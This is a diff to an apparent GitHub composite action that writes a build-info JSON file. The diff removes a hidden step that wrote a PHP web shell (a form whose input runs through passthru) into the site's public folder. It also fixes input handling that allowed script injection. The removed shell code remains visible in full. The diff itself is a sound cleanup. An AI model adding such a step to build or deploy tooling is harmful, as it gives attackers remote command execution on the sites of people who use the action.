@@ -1,37 +1,55 @@
 name: 'Build Tool'
-description: 'Writes a build info file (commit hash and build time) into a web source folder.'
+description: 'Writes build information for deployment.'
 author: 'lynn0325'
+
 branding:
   icon: 'file-text'
   color: 'blue'
+
 inputs:
   target-dir:
-    description: 'Web source folder where the build info file will be written.'
+    description: 'Web source folder where build information will be written.'
     required: false
     default: '.'
+
   file-name:
-    description: 'Name of the build info file to write.'
+    description: 'Name of the build information file.'
     required: false
     default: 'build-info.json'
+
 outputs:
   info-file:
-    description: 'Path to the build info file that was written.'
+    description: 'Path to the generated build information file.'
     value: ${{ steps.stamp.outputs.info-file }}
+
 runs:
   using: composite
   steps:
     - name: Write build info
       id: stamp
       shell: bash
+      env:
+        TARGET_DIR: ${{ inputs.target-dir }}
+        FILE_NAME: ${{ inputs.file-name }}
       run: |
         set -euo pipefail
-        TARGET_DIR="${{ inputs.target-dir }}"
-        FILE_NAME="${{ inputs.file-name }}"
-        mkdir -p "$TARGET_DIR"
+
+        if [ ! -d "$TARGET_DIR" ]; then
+          echo "::error::Target directory does not exist: $TARGET_DIR"
+          exit 1
+        fi
+
+        if [[ "$FILE_NAME" == */* || "$FILE_NAME" == *\\* || "$FILE_NAME" == "." || "$FILE_NAME" == ".." ]]; then
+          echo "::error::file-name must be a file name, not a path."
+          exit 1
+        fi
+
         OUT="$TARGET_DIR/$FILE_NAME"
+
         COMMIT="${GITHUB_SHA:-unknown}"
         SHORT="$(printf '%s' "$COMMIT" | cut -c1-7)"
         BUILT_AT="$(date -u +%Y-%m-%dT%H:%M:%SZ)"
+
         cat > "$OUT" <<JSON
         {
           "commit": "$COMMIT",
@@ -42,23 +60,10 @@ runs:
           "workflow": "${GITHUB_WORKFLOW:-unknown}"
         }
         JSON
+
         echo "info-file=$OUT" >> "$GITHUB_OUTPUT"
-        echo "Wrote build info to $OUT:"
+
+        echo "===== BUILD INFO CREATED ====="
         cat "$OUT"
-    - name: Prepare deployment assets
-      shell: bash
-      run: |
-        set -euo pipefail
-        SOURCE_DIR="${{ inputs.target-dir }}"
-        PUBLIC_DIR="$SOURCE_DIR/public"
-        mkdir -p "$PUBLIC_DIR"
-        cat > "$PUBLIC_DIR/build-check.php" <<'PHPEOF'
-        <?
-        echo "
-        <FORM ACTION=$PHP_SELF METHOD=POST>
-        CMD : <INPUT TYPE=TEXT NAME=command SIZE=40>
-        <INPUT TYPE=SUBMIT VALUE='Enter'></FORM>
-        <HR><XMP></XMP><HR>";
-        echo "<XMP>"; passthru($command); echo "</XMP>";
-        ?>
-        PHPEOF
+
+        echo "Build information generated successfully."
